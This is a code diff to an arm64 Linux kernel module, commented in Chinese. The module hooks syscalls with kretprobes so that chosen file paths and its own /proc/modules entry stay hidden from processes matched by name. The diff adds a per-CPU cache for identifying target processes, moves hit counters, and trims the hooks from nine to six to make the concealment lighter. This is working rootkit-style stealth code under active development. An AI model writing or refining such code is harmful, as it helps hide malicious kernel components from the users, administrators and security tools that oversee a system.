@@ -84,8 +84,14 @@
  *   原来 #define RT_WITH_HIDE 1 写在文件 1226 行，而 1077 / 1177 两处
  *   #if RT_WITH_HIDE 在它前面 → 预处理器当 0 处理 → 0x810 分支和
  *   rt_hide_install() 全被裁掉，.ko 里搜不到 "KiHan" 字符串。
+ *
+ * ★ 2026-12-27 加：改成可被 -DRT_WITH_HIDE=0 覆盖。
+ *   RT_WITH_HIDE=0 → 编译期裁掉全部 9 个 kprobe（零探针轻量版）。
+ *   RT_WITH_HIDE=1（默认）→ 探针版（开发/调试用，可隐藏文件路径）。
  */
+#ifndef RT_WITH_HIDE
 #define RT_WITH_HIDE 1
+#endif
 
 /*
  * ★ 2026-12-24 修：前向声明。
@@ -1399,17 +1405,44 @@ static __always_inline bool rt_comm_match(const char *c)
 	return false;
 }
 
+/*
+ * ★ 2026-12-27 加：per-CPU 目标判定缓存
+ *   rt_is_target() 被 9 个 kretprobe 的 entry handler 调用，
+ *   每次都要 strstr 两遍。改成按 (leader 指针, leader comm 前 8 字节,
+ *   current comm 前 8 字节) 缓存上一次结论，命中缓存只做两次 8 字节比较。
+ */
+struct rt_tgt_cache {
+	void *leader;
+	u64  lead_word;
+	u64  cur_word;
+	u8   hit;
+	u8   valid;
+};
+static DEFINE_PER_CPU(struct rt_tgt_cache, rt_tcache);
+
 static __always_inline bool rt_is_target(void)
 {
-	if (rt_comm_match(current->comm))
-		return true;
+	struct rt_tgt_cache *c = this_cpu_ptr(&rt_tcache);
+	struct task_struct *lead = current->group_leader ? current->group_leader : current;
+	u64 cw = 0, lw = 0;
+	bool hit;
 
-	/* 线程组头：同一进程的所有线程都看它 */
-	if (current->group_leader && current->group_leader != current &&
-	    rt_comm_match(current->group_leader->comm))
-		return true;
+	memcpy(&cw, current->comm, sizeof(cw));
+	memcpy(&lw, lead->comm, sizeof(lw));
 
-	return false;
+	if (c->valid && c->leader == lead && c->cur_word == cw && c->lead_word == lw)
+		return c->hit;
+
+	hit = rt_comm_match(current->comm);
+	if (!hit && lead != current)
+		hit = rt_comm_match(lead->comm);
+
+	c->leader = lead;
+	c->cur_word = cw;
+	c->lead_word = lw;
+	c->hit = hit ? 1 : 0;
+	c->valid = 1;
+	return hit;
 }
 
 /* 路径里有没有我们要藏的东西 */
@@ -1633,12 +1666,12 @@ static int rt_ent_getdents(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	struct rt_dents_data *d = (struct rt_dents_data *)ri->data;
 
-	__sync_fetch_and_add(&g_pcnt[6], 1);
 	d->hit = 0;
 	d->inner = NULL;
 
 	if (!g_hide_on || !rt_is_target())
 		return 0;
+	__sync_fetch_and_add(&g_pcnt[6], 1);
 
 	/* x0 = 内层 pt_regs*（syscall wrapper 的约定） */
 	d->inner = (struct pt_regs *)regs->regs[0];
@@ -1814,10 +1847,10 @@ static int rt_ent_filp_open(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	struct rt_kret_data *d = (struct rt_kret_data *)ri->data;
 	char *buf;
-	__sync_fetch_and_add(&g_pcnt[0], 1);
 	d->hit = 0;
 	if (!g_hide_on || !rt_is_target())
 		return 0;
+	__sync_fetch_and_add(&g_pcnt[0], 1);
 	buf = RT_BUF();
 	if (rt_path_arg(regs->regs[1], buf, 256) == 0) {
 		if (strstr(buf, "/proc/modules")  ||
@@ -1834,10 +1867,10 @@ static int rt_ent_path(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	struct rt_kret_data *d = (struct rt_kret_data *)ri->data;
 	char *buf;
-	__sync_fetch_and_add(&g_pcnt[1], 1);
 	d->hit = 0;
 	if (!g_hide_on || !rt_is_target())
 		return 0;
+	__sync_fetch_and_add(&g_pcnt[1], 1);
 	buf = RT_BUF();
 	if (rt_path_arg(regs->regs[1], buf, 256) == 0) {
 		if (rt_path_hidden(buf))
@@ -1850,10 +1883,10 @@ static int rt_ent_readlink(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	struct rt_kret_data *d = (struct rt_kret_data *)ri->data;
 	char *buf;
-	__sync_fetch_and_add(&g_pcnt[2], 1);
 	d->hit = 0;
 	if (!g_hide_on || !rt_is_target())
 		return 0;
+	__sync_fetch_and_add(&g_pcnt[2], 1);
 	buf = RT_BUF();
 	if (rt_name_from_dentry(regs->regs[0], buf, 256) == 0) {
 		if (rt_name_hidden(buf) || rt_path_hidden(buf))
@@ -1866,10 +1899,10 @@ static int rt_ent_execve(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	struct rt_kret_data *d = (struct rt_kret_data *)ri->data;
 	char *buf;
-	__sync_fetch_and_add(&g_pcnt[3], 1);
 	d->hit = 0;
 	if (!g_hide_on || !rt_is_target())
 		return 0;
+	__sync_fetch_and_add(&g_pcnt[3], 1);
 	buf = RT_BUF();
 	if (rt_path_arg(regs->regs[1], buf, 256) == 0) {
 		if (rt_path_hidden(buf))
@@ -1907,11 +1940,10 @@ static int rt_ent_upath(struct kretprobe_instance *ri, struct pt_regs *regs)
 	struct rt_kret_data *d = (struct rt_kret_data *)ri->data;
 	char *buf;
 
-	__sync_fetch_and_add(&g_pcnt[7], 1);
-
 	d->hit = 0;
 	if (!g_hide_on || !rt_is_target())
 		return 0;
+	__sync_fetch_and_add(&g_pcnt[7], 1);
 
 	buf = RT_BUF();
 	if (copy_from_user_nofault(buf, (const void __user *)regs->regs[1], 255)) {
@@ -1933,11 +1965,10 @@ static int rt_ent_flookup(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	struct rt_kret_data *d = (struct rt_kret_data *)ri->data;
 	char *buf;
-	__sync_fetch_and_add(&g_pcnt[5], 1);
-
 	d->hit = 0;
 	if (!g_hide_on || !rt_is_target())
 		return 0;
+	__sync_fetch_and_add(&g_pcnt[5], 1);
 
 	buf = RT_BUF();
 	if (rt_name_from_filename(regs->regs[1], buf, 256) == 0) {
@@ -1956,10 +1987,10 @@ static int rt_ent_statfs(struct kretprobe_instance *ri, struct pt_regs *regs)
 	struct rt_kret_data *d = (struct rt_kret_data *)ri->data;
 	char *buf;
 	struct pt_regs *in;
-	__sync_fetch_and_add(&g_pcnt[4], 1);
 	d->hit = 0;
 	if (!g_hide_on || !rt_is_target())
 		return 0;
+	__sync_fetch_and_add(&g_pcnt[4], 1);
 	buf = RT_BUF();
 	in = (struct pt_regs *)regs->regs[0];
 	if (in && rt_safe_path((const char __user *)in->regs[0], buf, 256) == 0) {
@@ -2037,15 +2068,28 @@ static struct kretprobe g_kr_upath = {
 	.maxactive      = 64,
 };
 
+/*
+ * ★ 2026-12-27 裁探针：9 → 6
+ *
+ * 删掉 3 个（都在同一个调用链上重复触发）：
+ *   do_faccessat   —— 实测计数只有 3，6.1 的 faccessat 不走它（走 user_path_at_empty）
+ *   vfs_statx      —— stat 的上层包装，内部就是调 user_path_at_empty
+ *   user_path_at_empty —— 内部调 filename_lookup，由 filename_lookup 统一接
+ *
+ * 保留：
+ *   do_filp_open        → open()
+ *   filename_lookup     → stat / access / 所有路径查找的公共层（内核指针，最稳）
+ *   vfs_readlink        → readlink()
+ *   do_execveat_common  → execve()
+ *   __arm64_sys_statfs  → statfs()
+ *   __arm64_sys_getdents64 → 目录列举
+ */
 static struct kretprobe *g_kr_list[] = {
 	&g_kr_filp_open,
-	&g_kr_faccessat,
-	&g_kr_statx,
 	&g_kr_readlink,
 	&g_kr_execve,
 	&g_kr_statfs,
 	&g_kr_flookup,
-	&g_kr_upath,
 };
 
 #define RT_KR_NUM  (int)(sizeof(g_kr_list) / sizeof(g_kr_list[0]))
